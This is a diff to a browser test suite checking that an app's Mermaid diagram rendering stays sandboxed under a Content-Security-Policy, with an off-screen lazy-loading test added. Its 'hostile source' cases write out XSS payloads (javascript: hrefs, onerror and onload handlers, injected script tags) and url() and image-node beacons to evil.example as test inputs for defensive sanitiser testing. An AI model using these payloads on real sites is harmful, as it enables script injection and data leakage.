@@ -3,11 +3,19 @@
  * Mermaid, in a real Chromium, in both appearances, with no error and no
  * request leaving the page; ZenUML refused without a request for its
  * package; what Mermaid registered equal to the table; hostile sources —
- * a directive, front matter, a label, a stylesheet — left with nothing
- * that runs, fetches or restyles, and the secured configuration as it
- * was; the desktop's, the phone's and the harness's chunks cut so a
- * screen with no diagram fetches none of Mermaid; and the daemon's own
- * code free of it.
+ * a directive, front matter, a label, a stylesheet, an image node, an
+ * outside paint — left with nothing that runs, fetches or restyles, and
+ * the secured configuration as it was; the desktop's, the phone's and the
+ * harness's chunks cut so a screen with no diagram on it fetches none of
+ * Mermaid; and the daemon's own code free of it.
+ *
+ * The harness page is served under the phone page's Content-Security-
+ * Policy (`PHONE_PAGE_CSP`; the desktop window's says the same of images,
+ * styles and fonts, and a test here holds the two to it). That is the
+ * screens' own guard for what Mermaid fetches as it draws — an image node
+ * or a `url(…)` paint reaches the live document before `cleanMermaidSvg`
+ * runs — so "no request leaving the page" is counted as the browser
+ * counts it: a load the policy refused never left.
  *
  * It needs a Chromium (`TEND_CHROMIUM`, or one under `/opt/pw-browsers`)
  * and a `vite build` of the harness and of both screens, so it runs with
@@ -23,6 +31,7 @@ import { tmpdir } from "node:os"
 import { join } from "node:path"
 import { chromium, type Browser, type Page } from "playwright"
 
+import { PHONE_PAGE_CSP } from "../../apps/daemon/src/phone/phone-app"
 import { ZENUML_REFUSAL } from "../../packages/renderer/src/boards/mermaid-render"
 import { DIAGRAM_BROKEN_TITLE } from "../../packages/renderer/src/boards/MermaidShape"
 import { HARNESS_OUT } from "./mermaid-harness.vite"
@@ -82,7 +91,8 @@ const serve = () =>
         ? join(fixtures, url.pathname.slice("/fixtures/".length))
         : join(HARNESS_OUT, url.pathname === "/" ? "mermaid-types.html" : url.pathname)
       if (!path.startsWith(HARNESS_OUT) && !path.startsWith(fixtures)) return new Response("no", { status: 404 })
-      return new Response(Bun.file(path))
+      /* The page under the phone's own policy, as the daemon serves it. */
+      return new Response(Bun.file(path), path.endsWith(".html") ? { headers: { "content-security-policy": PHONE_PAGE_CSP } } : {})
     },
   })
 
@@ -90,18 +100,24 @@ let browser: Browser
 let server: ReturnType<typeof serve>
 const url = (query: string) => `http://127.0.0.1:${server.port}/mermaid-types.html?${query}`
 
-type Opened = { page: Page; requests: string[]; errors: string[]; close: () => Promise<void> }
+/** `requests` is every load the page started; `refused` the ones the
+ *  page's policy stopped before they went to the network. */
+type Opened = { page: Page; requests: string[]; refused: string[]; errors: string[]; close: () => Promise<void> }
 
 /** A fresh context per page, so what one page fetched never counts for another. */
 const open = async (query: string, viewport = { width: 1440, height: 1000 }): Promise<Opened> => {
   const context = await browser.newContext({ viewport, deviceScaleFactor: 1 })
   const page = await context.newPage()
   const requests: string[] = []
+  const refused: string[] = []
   const errors: string[] = []
   page.on("request", (request) => requests.push(request.url()))
+  page.on("requestfailed", (request) => {
+    if (request.failure()?.errorText === "csp") refused.push(request.url())
+  })
   page.on("pageerror", (error) => errors.push(error.message))
   await page.goto(url(query))
-  return { page, requests, errors, close: () => context.close() }
+  return { page, requests, refused, errors, close: () => context.close() }
 }
 
 /** The diagram's state once it is no longer drawing. */
@@ -136,8 +152,20 @@ const boxes = (page: Page) =>
  *  (the harness's own entry is `mermaid-types-<hash>.js`). */
 const MERMAID_CHUNK = /\/assets\/mermaid(-parser)?-[A-Za-z0-9_-]{8}\.js$/
 const mermaidRequests = (requests: readonly string[]) => requests.filter((held) => MERMAID_CHUNK.test(held))
-/** The requests that left the page's own origin: a drawing must make none. */
+/** The loads aimed past the page's own origin: a drawing from the type table starts none. */
 const outside = (requests: readonly string[]) => requests.filter((held) => !held.startsWith(`http://127.0.0.1:${server.port}/`))
+/** The loads that left the page: aimed outside, and not refused by its policy. */
+const left = (it: Opened) => outside(it.requests).filter((held) => !it.refused.includes(held))
+
+/** A policy's directives by name, for holding two policies to each other. */
+const directivesOf = (csp: string): Map<string, string> =>
+  new Map(
+    csp
+      .split(";")
+      .map((directive) => directive.trim())
+      .filter((directive) => directive !== "")
+      .map((directive) => [directive.split(/\s+/)[0]!, directive.split(/\s+/).slice(1).sort().join(" ")]),
+  )
 
 /** The secured keys as Mermaid holds them once the page's diagram is drawn. */
 const securedConfigOf = (page: Page) =>
@@ -211,6 +239,37 @@ describe("the chunks", () => {
     expect(mermaidRequests(one.requests).filter((held) => !held.includes("mermaid-parser"))).toHaveLength(1)
     await one.close()
   }, 60_000)
+
+  test("a board whose only diagram is off screen never fetches a Mermaid chunk; a pan that brings it in fetches it once and draws", async () => {
+    /* The diagram at 2000,40 in a 1440-wide viewport at 1:1: past the right edge. */
+    const it = await open("fixture=10-pie.mmd&far=1")
+    await it.page.waitForSelector('[data-shape="flow"]')
+    await it.page.waitForTimeout(500)
+    expect(mermaidRequests(it.requests)).toEqual([])
+    expect(await it.page.evaluate(() => document.querySelector("[data-diagram]")?.getAttribute("data-diagram"))).toBe("drawing")
+    /* A middle-button drag of 1,200 px leftwards: the camera now shows 1200…2640. */
+    await it.page.mouse.move(1300, 500)
+    await it.page.mouse.down({ button: "middle" })
+    await it.page.mouse.move(100, 500, { steps: 6 })
+    await it.page.mouse.up({ button: "middle" })
+    expect(await settled(it.page)).toBe("drawn")
+    expect(mermaidRequests(it.requests).filter((held) => !held.includes("mermaid-parser"))).toHaveLength(1)
+    expect(it.errors).toEqual([])
+    await it.close()
+  }, 60_000)
+
+  test("the desktop window's policy and the phone page's say the same of what a page may load, so a drawing fetches nothing on either screen", () => {
+    const tauri = JSON.parse(readFileSync(join(root, "native/tend-shell/tauri.conf.json"), "utf8")) as { app: { security: { csp: string } } }
+    const desktop = directivesOf(tauri.app.security.csp)
+    const phone = directivesOf(PHONE_PAGE_CSP)
+    for (const directive of ["default-src", "img-src", "style-src", "font-src", "script-src"]) {
+      expect(phone.get(directive), directive).toBe(desktop.get(directive))
+    }
+    expect(phone.get("img-src")).toBe("'self' data:")
+    expect(phone.get("default-src")).toBe("'self'")
+    /* The one difference: the phone connects to the daemon that served it, the desktop to Tauri's IPC. */
+    expect(phone.get("connect-src")).toBe("'self'")
+  })
 })
 
 describe("what Mermaid registered", () => {
@@ -299,29 +358,63 @@ describe("every type in the table", () => {
 })
 
 describe("a hostile source", () => {
-  /* Each is drawn — a source Mermaid cannot parse would prove nothing of
-     what its styles or its labels reach — and each names what it aims at. */
-  const hostile: readonly { name: string; source: string }[] = [
+  /* Each parses — a source Mermaid cannot parse would prove nothing of
+     what its styles or its labels reach — and each names what it aims
+     at. `attempts` is what Mermaid starts loading from outside as it
+     draws, before the cleaner sees the drawing: the page's policy refuses
+     every one, so nothing leaves. `settles` is the face: an image the
+     policy refused cannot be decoded, and Mermaid gives up on the node. */
+  const hostile: readonly { name: string; source: string; attempts: readonly string[]; settles: "drawn" | "broken" }[] = [
     {
       name: "a click with a javascript href, a loose security level and another theme by directive, and a label that is HTML",
       source: `%%{init: {"securityLevel": "loose", "theme": "forest", "look": "handDrawn", "htmlLabels": true}}%%\nflowchart LR\n  A["<img src=https://evil.example/label.png onerror=alert(1)>"] --> B\n  click A href "javascript:alert(1)"\n  click B call alert()\n`,
+      attempts: [],
+      settles: "drawn",
     },
     {
       name: "a label that closes its tag and opens a script",
       source: `sequenceDiagram\n  participant A as </text></g><script>alert(1)</script><g><text>\n  A->>A: <svg onload=alert(1)>\n`,
+      attempts: [],
+      settles: "drawn",
     },
     {
       name: "a stylesheet by directive that would fetch from outside as Mermaid draws, and HTML labels by a nested key",
       source: `%%{init: {"themeCSS": ".node rect { mask-image: u\\\\72l(https://evil.example/tcp.svg); fill: red }", "flowchart": {"htmlLabels": true}}}%%\nflowchart TD\n  A["<img src=https://evil.example/nested.png>"] --> B\n`,
+      attempts: [],
+      settles: "drawn",
     },
     {
       name: "front matter that sets the theme, the look, HTML labels, a stylesheet and the security level",
       source: `---\nconfig:\n  theme: forest\n  look: handDrawn\n  htmlLabels: true\n  securityLevel: loose\n  themeCSS: ".node rect { mask-image: url(https://evil.example/fm.svg); }"\n---\nflowchart LR\n  A --> B\n`,
+      attempts: [],
+      settles: "drawn",
+    },
+    {
+      /* Mermaid's image node loads its picture with `new Image()` and
+         waits to decode it, before the drawing has a DOM at all. */
+      name: "a flowchart image node whose picture is an outside beacon",
+      source: `flowchart LR\n  A@{ img: "https://evil.example/beacon?board=1", label: "x" }\n`,
+      attempts: ["https://evil.example/beacon?board=1"],
+      settles: "broken",
+    },
+    {
+      /* A `style` statement is written onto the node as Mermaid lays it
+         out in the live render room; the browser resolves the paint. */
+      name: "a class diagram whose style paints a class with an outside url()",
+      source: `classDiagram\n  class A\n  style A fill:url(https://evil.example/clsst.svg)\n`,
+      attempts: ["https://evil.example/clsst.svg"],
+      settles: "drawn",
+    },
+    {
+      name: "a class diagram whose classDef paints a class with an outside url()",
+      source: `classDiagram\n  class A:::foo\n  classDef foo fill:url(https://evil.example/cls-classdef.svg)\n`,
+      attempts: ["https://evil.example/cls-classdef.svg"],
+      settles: "drawn",
     },
   ]
   for (const appearance of ["light", "dark"] as const) {
-    for (const { name, source } of hostile) {
-      test(`${name}: drawn in ${appearance} with nothing that runs, fetches or restyles, and the secured keys as Tend set them`, async () => {
+    for (const { name, source, attempts, settles } of hostile) {
+      test(`${name}: ${settles} in ${appearance} with nothing that runs, fetches or restyles, and the secured keys as Tend set them`, async () => {
         /* What a benign source leaves the configuration as, in this appearance. */
         const benign = await open(`fixture=01-flowchart-v2.mmd&appearance=${appearance}`)
         expect(await settled(benign.page)).toBe("drawn")
@@ -336,10 +429,11 @@ describe("a hostile source", () => {
 
         const it = await open(`source=${encodeURIComponent(source)}&appearance=${appearance}`)
         const state = await settled(it.page)
-        if (state !== "drawn") {
+        if (state !== settles) {
           const face = await faceOf(it.page)
           throw new Error(`${state} — ${face.title ?? face.lines.join(" / ")}`)
         }
+        if (settles === "broken") expect((await faceOf(it.page)).lines[0]).toBe(DIAGRAM_BROKEN_TITLE)
         const seen = await it.page.evaluate(() => {
           const sheet = document.querySelector("[data-sheet]")!
           return {
@@ -359,10 +453,13 @@ describe("a hostile source", () => {
           expect(style).not.toMatch(/evil\.example/)
           expect(style).not.toContain("@import")
         }
-        /* Nothing left the page while Mermaid drew — the render room is
-           live, so a stylesheet's fetch would show here, not on the sheet. */
-        expect(outside(it.requests)).toEqual([])
-        expect(it.requests.filter((held) => new URL(held).hostname === "evil.example")).toEqual([])
+        /* What Mermaid started loading from outside as it drew — the render
+           room is live, so it shows here, not on the sheet — is exactly what
+           the case names, and the page's policy refused every one: nothing
+           left the page. */
+        expect([...new Set(outside(it.requests))].sort()).toEqual([...attempts].sort())
+        expect([...new Set(it.refused)].sort()).toEqual([...attempts].sort())
+        expect(left(it)).toEqual([])
         expect(await securedConfigOf(it.page)).toEqual(expected)
         expect(it.errors).toEqual([])
         await it.close()
